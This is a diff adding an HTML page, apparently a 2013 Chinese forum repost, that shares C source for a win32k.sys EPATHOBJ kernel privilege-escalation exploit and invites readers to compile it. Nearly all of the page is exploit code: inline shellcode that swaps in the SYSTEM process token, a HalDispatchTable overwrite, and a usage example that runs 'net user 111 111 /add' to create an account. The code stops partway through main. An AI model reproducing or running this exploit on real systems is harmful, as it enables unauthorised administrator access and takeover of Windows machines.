@@ -1,0 +1,717 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>迟来的6.1礼物 EPATHOBJ 0day exploit</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>迟来的6.1礼物 EPATHOBJ 0day exploit</h1>
+
+<div class="meta">
+
+作者：sese
+
+<br>
+
+发布时间：2013-06-03 16:15:40
+
+<br>
+
+浏览：10258
+
+&nbsp;&nbsp;
+
+评论：42
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">迟来的6.1礼物 EPATHOBJ 0day exploit</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-06-03 16:15:40</span>
+<span class="meta_comments"><a href="articles-23037.html#comments">42</a></span>
+                        <span class="meta_author"><a href="members-profile-4955.html" title="sese" rel="author" class="article-meta-data"><i class="fa fa-user"></i>sese</a></span>
+                        <span class="meta_eyes">10258</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+在看雪上看到的 ，测试了一下，感觉还不错。win7上测试通过。<br>
+<br>
+根据店小弎的测试，据说在2003上第一次会蓝屏，第二次爆系统资源不足，第三次成功。<br>
+<br>
+各位机友自己去编译吧<br>
+<br>
+原帖内容如下：<br>
+Tavis Ormandy 在做压力测试的时候发现的这个漏洞.<br>
+<br>
+see:<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fblog.cmpxchg8b.com%2F" target="_blank">http://blog.cmpxchg8b.com/</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fseclists.org%2Ffulldisclosure%2F2013%2FMay%2F118" target="_blank">http://seclists.org/fulldisclosure/2013/May/118</a><br>
+<br>
+下面为利用代码:<div id="code0"><pre><code class="cpp">#include &lt;stdio.h&gt;<br>
+#include &lt;STDARG.H&gt;<br>
+#include &lt;stddef.h&gt;<br>
+#include &lt;windows.h&gt;<br>
+//#include &lt;ntstatus.h&gt;<br>
+<br>
+#pragma comment(lib, "gdi32")<br>
+#pragma comment(lib, "kernel32")<br>
+#pragma comment(lib, "user32")<br>
+<br>
+#define MAX_POLYPOINTS (8192 * 3)<br>
+#define MAX_REGIONS 8192<br>
+#define CYCLE_TIMEOUT 10000<br>
+<br>
+#pragma comment(linker, "/SECTION:.text,ERW")<br>
+<br>
+//<br>
+// win32k!EPATHOBJ::pprFlattenRec uninitialized Next pointer testcase.<br>
+//<br>
+// Tavis Ormandy &lt;taviso () cmpxchg8b com&gt;, March 2013<br>
+//<br>
+<br>
+POINT&nbsp; &nbsp;&nbsp; &nbsp; Points[MAX_POLYPOINTS];<br>
+BYTE&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;PointTypes[MAX_POLYPOINTS];<br>
+HRGN&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Regions[MAX_REGIONS];<br>
+ULONG&nbsp; &nbsp;&nbsp; &nbsp; NumRegion = 0;<br>
+HANDLE&nbsp; &nbsp;&nbsp; &nbsp;Mutex;<br>
+<br>
+// Log levels.<br>
+typedef enum { L_DEBUG, L_INFO, L_WARN, L_ERROR } LEVEL, *PLEVEL;<br>
+<br>
+VOID LogInit();<br>
+VOID LogRelase();<br>
+BOOL LogMessage(LEVEL Level, PCHAR Format, ...);<br>
+<br>
+// Copied from winddi.h from the DDK<br>
+#define PD_BEGINSUBPATH&nbsp; &nbsp;0x00000001<br>
+#define PD_ENDSUBPATH&nbsp; &nbsp;&nbsp;&nbsp;0x00000002<br>
+#define PD_RESETSTYLE&nbsp; &nbsp;&nbsp;&nbsp;0x00000004<br>
+#define PD_CLOSEFIGURE&nbsp; &nbsp; 0x00000008<br>
+#define PD_BEZIERS&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;0x00000010<br>
+<br>
+#define ENABLE_SWITCH_DESKTOP&nbsp;&nbsp;1<br>
+<br>
+typedef struct&nbsp;&nbsp;_POINTFIX<br>
+{<br>
+&nbsp; &nbsp; ULONG x;<br>
+&nbsp; &nbsp; ULONG y;<br>
+} POINTFIX, *PPOINTFIX;<br>
+<br>
+// Approximated from reverse engineering.<br>
+typedef struct _PATHRECORD {<br>
+&nbsp; &nbsp; struct _PATHRECORD *next;<br>
+&nbsp; &nbsp; struct _PATHRECORD *prev;<br>
+&nbsp; &nbsp; ULONG&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;flags;<br>
+&nbsp; &nbsp; ULONG&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;count;<br>
+&nbsp; &nbsp; POINTFIX&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;points[4];<br>
+} PATHRECORD, *PPATHRECORD;<br>
+<br>
+PPATHRECORD PathRecord;<br>
+PATHRECORD&nbsp;&nbsp;ExploitRecord = {0};<br>
+PPATHRECORD ExploitRecordExit;<br>
+<br>
+typedef struct _RTL_PROCESS_MODULE_INFORMATION {<br>
+&nbsp; &nbsp; HANDLE Section;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// Not filled in<br>
+&nbsp; &nbsp; PVOID MappedBase;<br>
+&nbsp; &nbsp; PVOID ImageBase;<br>
+&nbsp; &nbsp; ULONG ImageSize;<br>
+&nbsp; &nbsp; ULONG Flags;<br>
+&nbsp; &nbsp; USHORT LoadOrderIndex;<br>
+&nbsp; &nbsp; USHORT InitOrderIndex;<br>
+&nbsp; &nbsp; USHORT LoadCount;<br>
+&nbsp; &nbsp; USHORT OffsetToFileName;<br>
+&nbsp; &nbsp; UCHAR&nbsp;&nbsp;FullPathName[ 256 ];<br>
+} RTL_PROCESS_MODULE_INFORMATION, *PRTL_PROCESS_MODULE_INFORMATION;<br>
+<br>
+typedef struct _RTL_PROCESS_MODULES {<br>
+&nbsp; &nbsp; ULONG NumberOfModules;<br>
+&nbsp; &nbsp; RTL_PROCESS_MODULE_INFORMATION Modules[ 1 ];<br>
+} RTL_PROCESS_MODULES, *PRTL_PROCESS_MODULES;<br>
+<br>
+typedef ULONG ( __stdcall *NtQueryIntervalProfile_ ) ( ULONG, PULONG );<br>
+typedef ULONG ( __stdcall *NtQuerySystemInformation_ ) ( ULONG, PVOID, ULONG, PULONG );<br>
+typedef ULONG ( __stdcall *NtAllocateVirtualMemory_ ) ( HANDLE, PVOID, ULONG, PULONG, ULONG, ULONG );<br>
+typedef ULONG ( __stdcall *NtFreeVirtualMemory_)( HANDLE, PVOID, PULONG, ULONG);<br>
+<br>
+NtQueryIntervalProfile_&nbsp;&nbsp;NtQueryIntervalProfile;<br>
+NtAllocateVirtualMemory_ NtAllocateVirtualMemory;<br>
+NtQuerySystemInformation_ NtQuerySystemInformation;<br>
+NtFreeVirtualMemory_ NtFreeVirtualMemory;<br>
+ULONG&nbsp; &nbsp; PsInitialSystemProcess, PsReferencePrimaryToken, <br>
+&nbsp; &nbsp;&nbsp;&nbsp;PsGetThreadProcess, WriteToHalDispatchTable, FixAddress;<br>
+<br>
+void _declspec(naked) ShellCode()<br>
+{<br>
+&nbsp; &nbsp; __asm<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;pushad<br>
+&nbsp; &nbsp;&nbsp; &nbsp;pushfd<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov esi,PsReferencePrimaryToken<br>
+FindTokenOffset:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;lodsb<br>
+&nbsp; &nbsp;&nbsp; &nbsp;cmp al, 8Dh;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;jnz FindTokenOffset<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov edi,[esi+1]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov esi,PsInitialSystemProcess<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov esi,[esi]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;push fs:[124h]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov eax,PsGetThreadProcess<br>
+&nbsp; &nbsp;&nbsp; &nbsp;call eax<br>
+&nbsp; &nbsp;&nbsp; &nbsp;add esi, edi<br>
+&nbsp; &nbsp;&nbsp; &nbsp;push esi<br>
+&nbsp; &nbsp;&nbsp; &nbsp;add edi, eax<br>
+&nbsp; &nbsp;&nbsp; &nbsp;movsd<br>
+&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;;add token ref count.<br>
+&nbsp; &nbsp;&nbsp; &nbsp;pop esi<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov esi, [esi]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;and esi, 0xFFFFFFF8<br>
+&nbsp; &nbsp;&nbsp; &nbsp;lea eax, [esi-0x18]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov DWORD PTR [eax], 0x016B00B5<br>
+&nbsp; &nbsp;&nbsp; &nbsp;;fix the haltable<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov eax, WriteToHalDispatchTable<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov ecx, FixAddress<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov [ecx], 0xC3<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov DWORD PTR [eax], ecx<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;popfd<br>
+&nbsp; &nbsp;&nbsp; &nbsp;popad<br>
+&nbsp; &nbsp;&nbsp; &nbsp;;set ret code for NtQueryIntervalProfile<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov eax, [esp+0xc]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov DWORD PTR [eax+4], 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;mov DWORD PTR [eax+8], 0xC0000018<br>
+&nbsp; &nbsp;&nbsp; &nbsp;xor eax, eax<br>
+&nbsp; &nbsp;&nbsp; &nbsp;ret<br>
+&nbsp; &nbsp; }<br>
+}<br>
+<br>
+DWORD WINAPI WatchdogThread(LPVOID Parameter)<br>
+{<br>
+&nbsp;&nbsp;//<br>
+&nbsp; &nbsp; // This routine waits for a mutex object to timeout, then patches the<br>
+&nbsp; &nbsp; // compromised linked list to point to an exploit. We need to do this.<br>
+&nbsp; &nbsp; //<br>
+<br>
+&nbsp;&nbsp;LogMessage(L_INFO, "Watchdog thread %d waiting on Mutex", GetCurrentThreadId());<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; if (WaitForSingleObject(Mutex, CYCLE_TIMEOUT) == WAIT_TIMEOUT) {<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// It looks like the main thread is stuck in a call to FlattenPath(),<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// because the kernel is spinning in EPATHOBJ::bFlatten(). We can clean<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// up, and then patch the list to trigger our exploit.<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//<br>
+<br>
+&nbsp; &nbsp; while (NumRegion--)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;DeleteObject(Regions[NumRegion]);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LogMessage(L_ERROR, "InterlockedExchange(0x%08x, 0x%08x);", &amp;PathRecord-&gt;next, &amp;ExploitRecord);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;InterlockedExchange((PLONG)&amp;PathRecord-&gt;next, (LONG)&amp;ExploitRecord);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LogMessage(L_ERROR, "Mutex object did not timeout, list not patched");<br>
+&nbsp; &nbsp; }<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; return 0;<br>
+}<br>
+<br>
+void wellcome()<br>
+{<br>
+&nbsp;&nbsp;printf("\t\tthe win32k.sys EPATHOBJ 0day exploit\n");<br>
+&nbsp;&nbsp;printf("*******************************************************************\n");<br>
+&nbsp;&nbsp;printf("***\texploit by:&lt;progmboy&gt; &lt;[email]<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="4131332e2633202c2c24232e3801262c20282d6f222e2c">[email&nbsp;protected]</a>[/email]&gt;\t\t***\n");<br>
+&nbsp;&nbsp;printf("***\t0day finder:&lt;Tavis Ormandy&gt; &lt;[email]<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="790d180f100a16391a1409011a111e411b571a1614">[email&nbsp;protected]</a>[/email]&gt;\t***\n");<br>
+&nbsp;&nbsp;printf("***\ttested system:xp/2003/win7/2008 (*32bit*)\t\t***\n");<br>
+&nbsp;&nbsp;printf("*******************************************************************\n");<br>
+}<br>
+<br>
+void usage()<br>
+{<br>
+&nbsp;&nbsp;printf("\nusage:\n&lt;app&gt; &lt;cmd&gt; &lt;parameter&gt;\n");<br>
+&nbsp;&nbsp;printf("example:\napp.exe net \"user 111 111 /add\"");<br>
+}<br>
+<br>
+BOOL <br>
+FindAFixAddress(<br>
+&nbsp;&nbsp;ULONG NtoskrnlBase)<br>
+{<br>
+&nbsp;&nbsp;FixAddress = NtoskrnlBase + FIELD_OFFSET(IMAGE_DOS_HEADER, e_res2);<br>
+&nbsp;&nbsp;LogMessage(L_INFO, "Get FixAddress --&gt; 0x%08x", FixAddress);<br>
+&nbsp;&nbsp;return TRUE;<br>
+<br>
+}<br>
+<br>
+// 0x602464FF; /*jmp esp+0x60*/<br>
+// 0x51C3686A; /*push 0; ret*/<br>
+DWORD CheckMagicDword()<br>
+{<br>
+&nbsp;&nbsp;OSVERSIONINFOEX OSVer;<br>
+&nbsp;&nbsp;DWORD dwMagic = 0;<br>
+<br>
+&nbsp; &nbsp; OSVer.dwOSVersionInfoSize = sizeof(OSVERSIONINFOEX);<br>
+&nbsp; &nbsp; if(GetVersionEx((OSVERSIONINFO *)&amp;OSVer)){<br>
+&nbsp; &nbsp; switch(OSVer.dwMajorVersion){<br>
+&nbsp; &nbsp; case 5:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;dwMagic = 0x602464FF;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;break;<br>
+&nbsp; &nbsp; case 6:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;dwMagic = 0x642464FF;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;break;<br>
+&nbsp; &nbsp; default:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;dwMagic = 0;<br>
+&nbsp; &nbsp; }<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;return dwMagic;<br>
+}<br>
+<br>
+<br>
+int main(int argc, char **argv)<br>
+{<br>
+&nbsp; &nbsp; HANDLE&nbsp; &nbsp;&nbsp; &nbsp;Thread;<br>
+&nbsp; &nbsp; HDC&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Device;<br>
+&nbsp; &nbsp; ULONG&nbsp; &nbsp;&nbsp; &nbsp; Size;<br>
+&nbsp; &nbsp; ULONG&nbsp; &nbsp;&nbsp; &nbsp; PointNum;<br>
+&nbsp;&nbsp;int nret = 0;<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;DWORD MAGIC_DWORD = CheckMagicDword();<br>
+&nbsp; &nbsp; ULONG AllocSize = 0x1000, status, NtoskrnlBase;<br>
+&nbsp;&nbsp;RTL_PROCESS_MODULES&nbsp;&nbsp;module;<br>
+&nbsp;&nbsp;HMODULE ntoskrnl = NULL;<br>
+&nbsp;&nbsp;DWORD dwFix;<br>
+&nbsp;&nbsp;ULONG Address = MAGIC_DWORD &amp; 0xFFFFF000;<br>
+&nbsp;&nbsp;LONG ret;<br>
+&nbsp;&nbsp;BOOL bRet = FALSE;<br>
+#ifdef ENABLE_SWITCH_DESKTOP<br>
+&nbsp;&nbsp;HDESK hDesk;<br>
+#endif<br>
+&nbsp; &nbsp; HMODULE&nbsp;&nbsp;ntdll = GetModuleHandle( "ntdll.dll" );<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;wellcome();<br>
+<br>
+&nbsp;&nbsp;if (argc &lt; 2){<br>
+&nbsp; &nbsp; usage();<br>
+&nbsp; &nbsp; return -1;<br>
+&nbsp;&nbsp;}<br>
+<br>
+&nbsp;&nbsp;if (!MAGIC_DWORD){<br>
+&nbsp; &nbsp; LogMessage(L_ERROR, "unsupported system version\n");<br>
+&nbsp; &nbsp; return -1;<br>
+&nbsp;&nbsp;}<br>
+<br>
+&nbsp;&nbsp;LogInit();<br>
+<br>
+&nbsp;&nbsp;NtQueryIntervalProfile&nbsp; &nbsp; =&nbsp;&nbsp;(NtQueryIntervalProfile_)GetProcAddress( ntdll ,"NtQueryIntervalProfile" );<br>
+&nbsp; &nbsp; NtAllocateVirtualMemory&nbsp; &nbsp; =&nbsp;&nbsp;(NtAllocateVirtualMemory_)GetProcAddress( ntdll ,"NtAllocateVirtualMemory" );<br>
+&nbsp; &nbsp; NtQuerySystemInformation&nbsp;&nbsp;=&nbsp;&nbsp;(NtQuerySystemInformation_)GetProcAddress( ntdll ,"NtQuerySystemInformation" );<br>
+&nbsp;&nbsp;NtFreeVirtualMemory =&nbsp;&nbsp;(NtFreeVirtualMemory_)GetProcAddress( ntdll ,"NtFreeVirtualMemory" );<br>
+&nbsp; &nbsp; if ( !NtQueryIntervalProfile || !NtAllocateVirtualMemory || <br>
+&nbsp; &nbsp;&nbsp;&nbsp;!NtQuerySystemInformation || !NtFreeVirtualMemory){<br>
+&nbsp; &nbsp; LogMessage(L_ERROR, "get function address error\n");<br>
+&nbsp; &nbsp; LogRelase();<br>
+&nbsp; &nbsp; return -1;<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;//<br>
+&nbsp;&nbsp;// try to allocate memory.<br>
+&nbsp;&nbsp;//<br>
+<br>
+&nbsp;&nbsp;while (TRUE){<br>
+&nbsp; &nbsp; ret = NtAllocateVirtualMemory( (HANDLE)-1, &amp;Address, 0, &amp;AllocSize, MEM_RESERVE|MEM_COMMIT, PAGE_EXECUTE_READWRITE );<br>
+&nbsp; &nbsp; if(ret &lt; 0){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;MEMORY_BASIC_INFORMATION meminfo;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;LogMessage(L_ERROR, "allocate memory error code 0x%08x", ret);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;LogMessage(L_INFO, "try to free memory");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;if(VirtualQuery((LPVOID)Address, &amp;meminfo, sizeof(meminfo))){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LogMessage(L_INFO, "meminfo state %d %d\n", meminfo.State, meminfo.Protect);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;ret = NtFreeVirtualMemory((HANDLE)-1, &amp;Address, &amp;AllocSize, MEM_RELEASE);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;if (ret &lt; 0){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LogMessage(L_ERROR, "free memory error code 0x%08x", ret);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LogRelase();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return -1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;break;<br>
+&nbsp; &nbsp; }<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;//<br>
+&nbsp;&nbsp;// get the kernel info<br>
+&nbsp;&nbsp;//<br>
+<br>
+&nbsp; &nbsp; status = NtQuerySystemInformation( 11, &amp;module, sizeof(RTL_PROCESS_MODULES), NULL);//SystemModuleInformation 11<br>
+&nbsp; &nbsp; if ( status != 0xC0000004 ){<br>
+&nbsp; &nbsp; LogMessage(L_ERROR, "NtQuerySystemInformation error code:0x%08x\n", status);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LogRelase();<br>
+&nbsp; &nbsp; return -1;<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; NtoskrnlBase&nbsp; &nbsp;&nbsp;&nbsp;=&nbsp;&nbsp;(ULONG)module.Modules[0].ImageBase;<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp; // 把ntoskrnl.exe加载进来<br>
+&nbsp; &nbsp; //<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; ntoskrnl = LoadLibraryA( (LPCSTR)( module.Modules[0].FullPathName + module.Modules[0].OffsetToFileName ) );<br>
+&nbsp; &nbsp; if (ntoskrnl == NULL){<br>
+&nbsp; &nbsp; LogMessage(L_ERROR, "LoadLibraryA error code:0x%08x\n", GetLastError());<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LogRelase();<br>
+&nbsp; &nbsp; return -1;<br>
+&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; //<br>
+&nbsp; &nbsp; // 计算实际地址<br>
+&nbsp; &nbsp; //<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; WriteToHalDispatchTable =&nbsp;&nbsp;(ULONG)GetProcAddress(ntoskrnl,"HalDispatchTable") - (ULONG)ntoskrnl + NtoskrnlBase + 4;<br>
+&nbsp; &nbsp; PsInitialSystemProcess =&nbsp;&nbsp;(ULONG)GetProcAddress(ntoskrnl,"PsInitialSystemProcess") - (ULONG)ntoskrnl + NtoskrnlBase;<br>
+&nbsp; &nbsp; PsReferencePrimaryToken = (ULONG)GetProcAddress(ntoskrnl,"PsReferencePrimaryToken") - (ULONG)ntoskrnl + NtoskrnlBase;<br>
+&nbsp; &nbsp; PsGetThreadProcess =&nbsp;&nbsp;(ULONG)GetProcAddress(ntoskrnl,"PsGetThreadProcess") - (ULONG)ntoskrnl + NtoskrnlBase;<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;if(!FindAFixAddress(NtoskrnlBase)){<br>
+&nbsp; &nbsp; LogMessage(L_ERROR, "Can not Find A Fix Address\n");<br>
+&nbsp; &nbsp; nret = -1;<br>
+&nbsp; &nbsp; goto __end;<br>
+&nbsp;&nbsp;}<br>
+<br>
+&nbsp;&nbsp;//<br>
+&nbsp; &nbsp; // Create our PATHRECORD in user space we will get added to the EPATHOBJ<br>
+&nbsp; &nbsp; // pathrecord chain.<br>
+&nbsp; &nbsp; //<br>
+<br>
+&nbsp;&nbsp;PathRecord = (PPATHRECORD)VirtualAlloc(NULL,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;sizeof(PATHRECORD),<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;MEM_COMMIT | MEM_RESERVE,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;PAGE_EXECUTE_READWRITE);<br>
+<br>
+&nbsp; &nbsp; LogMessage(L_INFO, "Alllocated userspace PATHRECORD () %p", PathRecord);<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;//<br>
+&nbsp; &nbsp; // Initialize with recognizable debugging values.<br>
+&nbsp; &nbsp; //<br>
+<br>
+&nbsp;&nbsp;FillMemory(PathRecord, sizeof(PATHRECORD), 0xCC);<br>
+<br>
+&nbsp; &nbsp; PathRecord-&gt;next&nbsp; &nbsp; = PathRecord;<br>
+&nbsp; &nbsp; PathRecord-&gt;prev&nbsp; &nbsp; = (PPATHRECORD)(0x42424242);<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;//<br>
+&nbsp; &nbsp; // You need the PD_BEZIERS flag to enter EPATHOBJ::pprFlattenRec() from<br>
+&nbsp; &nbsp; // EPATHOBJ::bFlatten(). We don't set it so that we can trigger an infinite<br>
+&nbsp; &nbsp; // loop in EPATHOBJ::bFlatten().<br>
+&nbsp; &nbsp; //<br>
+<br>
+&nbsp;&nbsp;PathRecord-&gt;flags&nbsp; &nbsp;= 0;<br>
+<br>
+&nbsp; &nbsp; LogMessage(L_INFO, "&nbsp;&nbsp;-&gt;next&nbsp;&nbsp;@ %p", PathRecord-&gt;next);<br>
+&nbsp; &nbsp; LogMessage(L_INFO, "&nbsp;&nbsp;-&gt;prev&nbsp;&nbsp;@ %p", PathRecord-&gt;prev);<br>
+&nbsp; &nbsp; LogMessage(L_INFO, "&nbsp;&nbsp;-&gt;flags @ %u", PathRecord-&gt;flags);<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;ExploitRecordExit = (PPATHRECORD)MAGIC_DWORD;<br>
+&nbsp;&nbsp;ExploitRecordExit-&gt;next = NULL;<br>
+&nbsp;&nbsp;ExploitRecordExit-&gt;next = NULL;<br>
+&nbsp;&nbsp;ExploitRecordExit-&gt;flags = PD_BEGINSUBPATH;<br>
+&nbsp;&nbsp;ExploitRecordExit-&gt;count = 0;<br>
+&nbsp;&nbsp;<br>
+<br>
+&nbsp;&nbsp;ExploitRecord.next&nbsp;&nbsp;= (PPATHRECORD)MAGIC_DWORD;<br>
+&nbsp; &nbsp; ExploitRecord.prev&nbsp;&nbsp;= (PPATHRECORD)WriteToHalDispatchTable;<br>
+&nbsp; &nbsp; ExploitRecord.flags = PD_BEZIERS | PD_BEGINSUBPATH;<br>
+&nbsp;&nbsp;ExploitRecord.count = 4;<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; LogMessage(L_INFO, "Creating complex bezier path with %x", (ULONG)(PathRecord) &gt;&gt; 4);<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;//<br>
+&nbsp; &nbsp; // Generate a large number of Belier Curves made up of pointers to our<br>
+&nbsp; &nbsp; // PATHRECORD object.<br>
+&nbsp; &nbsp; //<br>
+<br>
+&nbsp;&nbsp;for (PointNum = 0; PointNum &lt; MAX_POLYPOINTS; PointNum++) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Points[PointNum].x&nbsp; &nbsp;&nbsp; &nbsp;= (ULONG)(PathRecord) &gt;&gt; 4;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Points[PointNum].y&nbsp; &nbsp;&nbsp; &nbsp;= (ULONG)(PathRecord) &gt;&gt; 4;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;PointTypes[PointNum]&nbsp; &nbsp; = PT_BEZIERTO;<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp;&nbsp;//<br>
+&nbsp; &nbsp; // Switch to a dedicated desktop so we don't spam the visible desktop with<br>
+&nbsp; &nbsp; // our Lines (Not required, just stops the screen from redrawing slowly).<br>
+&nbsp; &nbsp; //<br>
+#ifdef ENABLE_SWITCH_DESKTOP<br>
+&nbsp;&nbsp;hDesk = CreateDesktop( "DontPanic",<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;NULL,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;NULL,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;0,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;GENERIC_ALL,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;NULL);<br>
+&nbsp;&nbsp;if (hDesk){<br>
+&nbsp; &nbsp; SetThreadDesktop(hDesk);<br>
+&nbsp;&nbsp;}<br>
+#endif<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;while (TRUE){<br>
+<br>
